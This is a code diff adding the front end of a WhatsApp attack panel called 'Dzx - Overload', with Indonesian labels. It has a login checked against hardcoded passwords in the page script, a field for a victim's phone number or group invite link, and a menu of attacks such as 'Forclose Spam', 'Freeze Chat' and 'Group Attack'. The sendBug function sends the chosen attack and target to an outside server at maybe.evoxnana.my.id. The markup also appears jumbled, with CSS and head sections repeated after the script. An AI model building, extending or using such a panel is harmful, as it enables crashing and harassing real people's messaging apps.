@@ -635,6 +635,788 @@
 
   <!-- List Bug (isi pakai button semua) -->
   <div id="bugList" class="bug-list hidden">
+    <button class="bug-item" data-bug="delayvisible"><i class="fas fa-dizzy"></i> Delay Quota</button>
+    <button class="bug-item" data-bug="confusion"><i class="fas fa-eye"></i> Forclose Clik</button>
+    <button class="bug-item" data-bug="forclosespam"><i class="fas fa-bomb"></i> Forclose Spam</button>
+    <button class="bug-item" data-bug="delayblank"><i class="fas fa-square"></i> Attcack Ui</button>
+    <button class="bug-item" data-bug="iosinvis"><i class="fab fa-apple"></i> Freeze Chat</button>
+    <button class="bug-item" data-bug="group"><i class="fas fa-users"></i> Group Attack</button>
+  </div>
+</div>
+
+    
+    <button id="sendBtn" class="neon-button" onclick="sendBug()">
+      <i class="fas fa-bug"></i> Kirim Bug
+    </button>
+    
+    <button class="small-button" onclick="logout()">
+      <i class="fas fa-sign-out-alt"></i> Logout
+    </button>
+    
+    <div id="result" class="notification"></div>
+    
+    <div class="contact">
+      <p>Contact Developer:</p>
+      <a href="https://t.me/DayzxTecj" target="_blank">
+        <i class="fab fa-telegram"></i> @axpaw O`Dayzx
+      </a>
+    </div>
+  </div>
+
+  <script src="https://cdn.jsdelivr.net/npm/particles.js@2.0.0/particles.min.js"></script>
+  <script>
+    // Particles.js configuration
+    
+// === Particles.js config ===
+particlesJS("particles-js", {
+  particles: {
+    number: { value: 60, density: { enable: true, value_area: 800 }},
+    color: { value: "#0ff" },
+    shape: { type: "circle" },
+    opacity: { value: 0.4 },
+    size: { value: 3, random: true },
+    line_linked: { enable: true, distance: 150, color: "#0ff", opacity: 0.3, width: 1 },
+    move: { enable: true, speed: 2, direction: "none", random: false }
+  },
+  interactivity: {
+    events: { onhover: { enable: true, mode: "grab" }, onclick: { enable: false } },
+    modes: { grab: { distance: 200, line_linked: { opacity: 1 } } }
+  },
+  retina_detect: true
+});
+
+// === User data ===
+const defaultUsers = [
+  { username: "dayzx", password: "dayzx21" },
+  { username: "admin", password: "admin123" }
+];
+
+// === Init ===
+let selectedBug = "delayinvis";
+
+// === Bug menu toggle ===
+function toggleBugMenu() {
+  document.getElementById("bugList").classList.toggle("hidden");
+}
+
+document.querySelectorAll(".bug-item").forEach(item => {
+  item.addEventListener("click", () => {
+    selectedBug = item.getAttribute("data-bug");
+    document.getElementById("bugLabel").textContent = item.textContent;
+    document.getElementById("bugList").classList.add("hidden");
+  });
+});
+
+// === Clipboard paste ===
+async function pasteText() {
+  try {
+    const text = await navigator.clipboard.readText();
+    document.getElementById("target").value = text;
+  } catch (err) {
+    showResult("Gagal membaca clipboard", "error");
+  }
+}
+
+// === Login ===
+function login() {
+  const username = document.getElementById('username').value.trim();
+  const password = document.getElementById('password').value.trim();
+  const resultDiv = document.getElementById('login-result');
+
+  resultDiv.style.display = 'none';
+  resultDiv.classList.remove('error', 'success');
+
+  if (!username || !password) {
+    showResult('Please fill in all fields', 'error');
+    return;
+  }
+
+  const found = defaultUsers.find(u => u.username === username && u.password === password);
+
+  if (found) {
+    saveSession(found);
+    showDashboard(found);
+    showResult('Login successful!', 'success');
+  } else {
+    showResult('Invalid username or password', 'error');
+  }
+}
+
+function showResult(message, type) {
+  const resultDiv = document.getElementById('login-result');
+  resultDiv.textContent = message;
+  resultDiv.className = type;
+  resultDiv.style.display = 'block';
+}
+
+// === Session ===
+function saveSession(user) {
+  sessionStorage.setItem("currentUser", JSON.stringify(user));
+}
+
+function getSession() {
+  return JSON.parse(sessionStorage.getItem("currentUser"));
+}
+
+function showDashboard(user) {
+  document.getElementById("login-box").classList.add("hidden");
+  document.getElementById("main-box").classList.remove("hidden");
+  document.getElementById("userLabel").innerText = user.username;
+}
+
+function logout() {
+  sessionStorage.removeItem("currentUser");
+  document.getElementById("main-box").classList.add("hidden");
+  document.getElementById("login-box").classList.remove("hidden");
+  document.getElementById('username').value = '';
+  document.getElementById('password').value = '';
+}
+
+// === Auto-login check ===
+window.onload = function() {
+  const user = getSession();
+  if (user) { showDashboard(user); }
+
+  // Enter key = login atau kirim bug
+  document.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') {
+      if (!document.getElementById("login-box").classList.contains("hidden")) {
+        login();
+      } else {
+        sendBug();
+      }
+    }
+  });
+};
+
+// === Popup ===
+function showPopup(message) {
+  document.getElementById("popup-message").innerHTML = message;
+  document.getElementById("popup").classList.remove("hidden");
+}
+
+function closePopup() {
+  document.getElementById("popup").classList.add("hidden");
+}
+
+// === Send Bug ===
+async function sendBug() {
+  const input = document.getElementById("target").value.trim();
+  const resDiv = document.getElementById("result");
+  const btn = document.getElementById("sendBtn");
+
+  // Validasi
+  if (selectedBug === "group") {
+    const inviteLinkRegex = /https?:\/\/chat\.whatsapp\.com\/([A-Za-z0-9_-]{22})/;
+    if (!inviteLinkRegex.test(input)) {
+      resDiv.innerText = "Masukkan link grup WhatsApp yang valid!";
+      resDiv.style.color = "crimson";
+      resDiv.style.display = "block";
+      return;
+    }
+  } else {
+    if (!/^\d+(@s\.whatsapp\.net)?$/.test(input)) {
+      resDiv.innerText = "Masukkan nomor WA yang valid!";
+      resDiv.style.color = "crimson";
+      resDiv.style.display = "block";
+      return;
+    }
+  }
+
+  const target = input.includes("@s.whatsapp.net")
+    ? input
+    : (selectedBug === "group" ? input : `${input}@s.whatsapp.net`);
+
+  btn.disabled = true;
+  const originalHTML = btn.innerHTML;
+  btn.innerHTML = '<span class="spinner"></span> Mengirim...';
+  resDiv.style.display = "none";
+
+  try {
+    const res = await fetch(
+  `http://maybe.evoxnana.my.id:2054/evolution?type=${encodeURIComponent(selectedBug)}&chatId=${encodeURIComponent(target)}`
+);
+
+    const json = await res.json();
+    showPopup(`Dzx - Overload Bug <b>${selectedBug}</b> successfully sent to <b>${input}</b>`);
+  } catch (err) {
+    resDiv.innerText = "❌ Gagal fetch: " + err;
+    resDiv.style.color = "crimson";
+    resDiv.style.display = "block";
+  }
+
+  btn.disabled = false;
+  btn.innerHTML = originalHTML;
+}
+</script>
+    }
+    
+    @keyframes moveGlow {
+      0%, 100% {
+        transform: translate(0, 0) scale(1);
+      }
+      50% {
+        transform: translate(50px, 50px) scale(1.2);
+      }
+    }
+    
+    .glass-box {
+      background: var(--glass-bg);
+      border: 1px solid var(--glass-border);
+      border-radius: 20px;
+      padding: 30px;
+      backdrop-filter: blur(10px);
+      box-shadow: 0 0 25px rgba(255, 255, 255, 0.1);
+      z-index: 2;
+      max-width: 500px;
+      width: 100%;
+      transition: all 0.3s ease;
+    }
+    
+    .glass-box:hover {
+      box-shadow: 0 0 35px rgba(0, 255, 255, 0.2);
+    }
+    
+    .logo {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+    
+    .logo img {
+      width: 100px;
+      height: 100px;
+      border-radius: 50%;
+      border: 2px solid var(--neon-blue);
+      box-shadow: 0 0 20px var(--neon-blue);
+      padding: 3px;
+    }
+    
+    h1 {
+      font-size: 2rem;
+      text-align: center;
+      margin-bottom: 25px;
+      color: white;
+      text-shadow: 
+        0 0 5px #fff,
+        0 0 10px #fff,
+        0 0 20px var(--neon-blue),
+        0 0 30px var(--neon-blue),
+        0 0 40px var(--neon-blue);
+      animation: pulsate 1.5s infinite alternate;
+    }
+    
+    @keyframes pulsate {
+      0%, 100% {
+        text-shadow: 
+          0 0 5px #fff,
+          0 0 10px #fff,
+          0 0 20px var(--neon-blue),
+          0 0 30px var(--neon-blue),
+          0 0 40px var(--neon-blue);
+      }
+      50% {
+        text-shadow: 
+          0 0 5px #fff,
+          0 0 10px #fff,
+          0 0 15px var(--neon-blue),
+          0 0 20px var(--neon-blue),
+          0 0 25px var(--neon-blue);
+      }
+    }
+    
+    .input-group {
+      position: relative;
+      margin-bottom: 20px;
+    }
+    
+    .input-group input {
+      width: 100%;
+      padding: 15px 20px;
+      font-size: 1rem;
+      background: rgba(0, 0, 0, 0.3);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 10px;
+      color: white;
+      transition: all 0.3s ease;
+    }
+    
+    .input-group input:focus {
+      outline: none;
+      border-color: var(--neon-blue);
+      box-shadow: 0 0 10px var(--neon-blue);
+    }
+    
+    .input-group i {
+      position: absolute;
+      right: 15px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: rgba(255, 255, 255, 0.5);
+    }
+    
+    .neon-button {
+      width: 100%;
+      padding: 14px;
+      background: transparent;
+      border: 2px solid var(--neon-blue);
+      border-radius: 50px;
+      color: white;
+      font-size: 1.1rem;
+      cursor: pointer;
+      position: relative;
+      overflow: hidden;
+      transition: all 0.3s ease;
+      box-shadow: 
+        0 0 10px var(--neon-blue),
+        inset 0 0 10px rgba(0, 255, 255, 0.1);
+      z-index: 1;
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+    
+    .neon-button:hover {
+      background: var(--neon-blue);
+      color: black;
+      box-shadow: 
+        0 0 20px var(--neon-blue),
+        0 0 40px var(--neon-blue),
+        inset 0 0 10px rgba(255, 255, 255, 0.5);
+    }
+    
+    .neon-button::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(
+        90deg,
+        transparent,
+        rgba(255, 255, 255, 0.3),
+        transparent
+      );
+      transition: 0.5s;
+      z-index: -1;
+    }
+    
+    .neon-button:hover::before {
+      left: 100%;
+    }
+    
+    .additional-links {
+      display: flex;
+      justify-content: space-between;
+      margin-top: 20px;
+      font-size: 0.9rem;
+    }
+    
+    .additional-links a {
+      color: var(--neon-blue);
+      text-decoration: none;
+      transition: all 0.3s ease;
+    }
+    
+    .additional-links a:hover {
+      text-shadow: 0 0 5px var(--neon-blue);
+    }
+    
+    .notification {
+      text-align: center;
+      margin-top: 15px;
+      padding: 10px;
+      border-radius: 5px;
+      display: none;
+    }
+    
+    .notification.error {
+      background: rgba(255, 0, 0, 0.2);
+      border: 1px solid rgba(255, 0, 0, 0.5);
+      color: #ff4d4d;
+    }
+    
+    .notification.success {
+      background: rgba(0, 255, 0, 0.2);
+      border: 1px solid rgba(0, 255, 0, 0.5);
+      color: #0f0;
+    }
+    
+    /* Profile Section */
+    .profile {
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      margin-bottom: 25px;
+    }
+    
+    .profile img {
+      width: 65px;
+      height: 65px;
+      border-radius: 50%;
+      border: 2px solid var(--neon-blue);
+      box-shadow: 0 0 15px var(--neon-blue);
+    }
+    
+    .profile-info h2 {
+      font-size: 1.2rem;
+      color: var(--neon-blue);
+      text-shadow: 0 0 5px var(--neon-blue);
+    }
+    
+    .status {
+      font-size: 0.9rem;
+      color: #bbbbbb;
+    }
+    
+    .status i {
+      color: var(--neon-green);
+      margin-right: 5px;
+      text-shadow: 0 0 5px var(--neon-green);
+    }
+    
+    /* Bug Options */
+    .bug-options {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 12px;
+      margin-bottom: 20px;
+    }
+    
+    .bug-card {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 15px;
+      padding: 12px 10px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      text-align: center;
+      flex-direction: column;
+    }
+    
+    .bug-card i {
+      font-size: 1.5rem;
+      color: var(--neon-blue);
+      text-shadow: 0 0 5px var(--neon-blue);
+    }
+    
+    .bug-card span {
+      font-size: 0.9rem;
+      color: white;
+    }
+    
+    .bug-card:hover {
+      background: rgba(255, 255, 255, 0.1);
+      transform: translateY(-2px);
+      box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+    }
+    
+    .bug-card.active {
+      border: 2px solid var(--neon-blue);
+      box-shadow: 0 0 12px var(--neon-blue);
+      background: rgba(0, 255, 255, 0.1);
+    }
+    
+    .small-button {
+      background: rgba(255, 255, 255, 0.1);
+      border: 1px solid var(--neon-blue);
+      color: var(--neon-blue);
+      font-size: 0.85rem;
+      padding: 8px 16px;
+      border-radius: 12px;
+      margin-top: 15px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      width: fit-content;
+      display: block;
+      margin-left: auto;
+      margin-right: auto;
+    }
+    
+    .small-button:hover {
+      background: rgba(255, 255, 255, 0.2);
+      box-shadow: 0 0 10px var(--neon-blue);
+    }
+    
+    .contact {
+      margin-top: 20px;
+      color: white;
+      text-align: center;
+      font-size: 0.9rem;
+    }
+    
+    .contact a {
+      color: var(--neon-blue);
+      text-decoration: none;
+      transition: all 0.3s ease;
+    }
+    
+    .contact a:hover {
+      text-shadow: 0 0 5px var(--neon-blue);
+    }
+    
+    /* Box utama "Pilih Bug" */
+.select-box {
+  background: #0b0b0b;
+  border: 2px solid #00bfff; /* biru neon */
+  border-radius: 10px;
+  padding: 12px;
+  color: #00bfff;
+  font-weight: bold;
+  cursor: pointer;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  box-shadow: 0 0 10px rgba(0,191,255,0.6);
+}
+
+/* List bug */
+.bug-list {
+  margin-top: 8px;
+  display: flex;
+  flex-direction: column;
+  gap: 8px;
+}
+
+/* Tombol bug */
+.bug-item {
+  background: #0a0a0a; /* hitam pekat */
+  border: 2px solid #004080; /* biru gelap */
+  border-radius: 8px;
+  padding: 10px;
+  color: #1e90ff; /* biru neon */
+  font-weight: bold;
+  cursor: pointer;
+  text-align: left;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  transition: 0.25s;
+}
+
+.bug-item:hover {
+  background: rgba(30, 144, 255, 0.15); /* biru transparan */
+  color: #00bfff;
+  transform: translateX(5px);
+  box-shadow: 0 0 15px rgba(0,191,255,0.6);
+}
+
+    
+    /* Popup */
+    #popup {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.7);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+      backdrop-filter: blur(5px);
+    }
+    
+    .popup-content {
+      background: #1a1a2e;
+      color: var(--neon-blue);
+      padding: 30px;
+      border-radius: 15px;
+      text-align: center;
+      max-width: 90%;
+      width: 400px;
+      box-shadow: 0 0 30px var(--neon-blue);
+      border: 1px solid var(--neon-blue);
+      animation: fadeIn 0.3s ease-in-out;
+      position: relative;
+    }
+    
+    .popup-content .close-btn {
+      position: absolute;
+      top: 10px;
+      right: 15px;
+      font-size: 1.5rem;
+      color: #ff4d4d;
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+    
+    .popup-content .close-btn:hover {
+      text-shadow: 0 0 5px #ff4d4d;
+    }
+    
+    @keyframes fadeIn {
+      from { opacity: 0; transform: scale(0.9); }
+      to { opacity: 1; transform: scale(1); }
+    }
+    
+    .hidden {
+      display: none !important;
+    }
+    
+    /* Particles */
+    #particles-js {
+      position: fixed;
+      width: 100%;
+      height: 100%;
+      z-index: -1;
+    }
+    
+    /* Spinner */
+    .spinner {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 3px solid rgba(255, 255, 255, 0.3);
+      border-radius: 50%;
+      border-top-color: var(--neon-blue);
+      animation: spin 1s ease-in-out infinite;
+    }
+    
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    /* Scrollbar */
+    ::-webkit-scrollbar {
+      width: 8px;
+    }
+    
+    ::-webkit-scrollbar-track {
+      background: rgba(0, 0, 0, 0.2);
+      border-radius: 10px;
+    }
+    
+    .neon-button:active::after {
+  content: '';
+  position: absolute;
+  width: 200%;
+  height: 200%;
+  top: 50%;
+  left: 50%;
+  transform: translate(-50%, -50%) scale(0);
+  background: rgba(255, 255, 255, 0.5);
+  border-radius: 50%;
+  animation: ripple 0.6s ease-out;
+  z-index: 0;
+}
+
+@keyframes ripple {
+  to { transform: translate(-50%, -50%) scale(1); opacity: 0; }
+}
+
+.neon-button:hover {
+  transform: scale(1.05);
+}
+
+    
+    ::-webkit-scrollbar-thumb {
+      background: var(--neon-blue);
+      border-radius: 10px;
+    }
+    
+    ::-webkit-scrollbar-thumb:hover {
+      background: var(--neon-green);
+    }
+    
+    /* Responsive */
+    @media (max-width: 600px) {
+      .bug-options {
+        grid-template-columns: 1fr;
+      }
+      
+      .glass-box {
+        padding: 20px;
+      }
+      
+      h1 {
+        font-size: 1.7rem;
+      }
+      
+      .additional-links {
+        flex-direction: column;
+        align-items: center;
+        gap: 10px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div id="particles-js"></div>
+  <div class="neon-glow"></div>
+  <div class="neon-glow"></div>
+  <div class="neon-glow"></div>
+  
+  <!-- Popup -->
+  <div id="popup" class="hidden">
+    <div class="popup-content">
+      <span class="close-btn" onclick="closePopup()">&times;</span>
+      <p id="popup-message"></p>
+    </div>
+  </div>
+
+  <!-- Login Box -->
+  <div id="login-box" class="glass-box">
+    <div class="logo">
+      <img src="https://k.top4top.io/s_3512vam160.png" alt="Logo">
+    </div>
+    
+    <h1>Dzx - Overload</h1>
+    
+    <div class="input-group">
+      <input type="text" id="username" placeholder="Username">
+      <i class="fas fa-user"></i>
+    </div>
+    
+    <div class="input-group">
+      <input type="password" id="password" placeholder="Password">
+      <i class="fas fa-lock"></i>
+    </div>
+    
+    <button class="neon-button" onclick="login()">
+      <i class="fas fa-sign-in-alt"></i> LOGIN
+    </button>
+    
+    <div class="additional-links">
+      <a href="#"><i class="fas fa-key"></i> Forgot Password?</a>
+      <a href="#"><i class="fas fa-user-plus"></i> Register</a>
+    </div>
+    
+    <div id="login-result" class="notification"></div>
+  </div>
+
+  <!-- Main Box (Bug Section) -->
+  <div id="main-box" class="glass-box hidden">
+    <div class="profile">
+      <img src="https://k.top4top.io/s_3512vam160.png" alt="profile">
+      <div class="profile-info">
+        <h2 id="userLabel">Api Bug</h2>
+        <span class="status"><i class="fas fa-circle"></i> Connected</span>
+      </div>
+    </div>
+    
+    <h1 class="neon"><i class="fab fa-whatsapp"></i> Dzx - Overload</h1>
+    
+    <div class="input-group">
+      <input type="text" id="target" placeholder="628xxxx atau link grup WA">
+      <button class="neon-button" style="width: auto; padding: 10px 15px;" onclick="pasteText()"><i class="fas fa-paste"></i></button>
+    </div>
+    
+   <!-- Bug Menu -->
+<div class="bug-menu">
+  <!-- Tombol utama -->
+  <div id="bugBtn" class="select-box" onclick="toggleBugMenu()">
+    <i class="fas fa-bug"></i> <span id="bugLabel">Pilih Bug</span>
+    <i class="fas fa-chevron-down" style="margin-left:auto;"></i>
+  </div>
+
+  <!-- List Bug (isi pakai button semua) -->
+  <div id="bugList" class="bug-list hidden">
     <button class="bug-item" data-bug="delayinvis"><i class="fas fa-clock"></i> Delay Invisible</button>
     <button class="bug-item" data-bug="maklo"><i class="fas fa-ghost"></i> Maklo Bug</button>
     <button class="bug-item" data-bug="confusion"><i class="fas fa-dizzy"></i> Confusion</button>
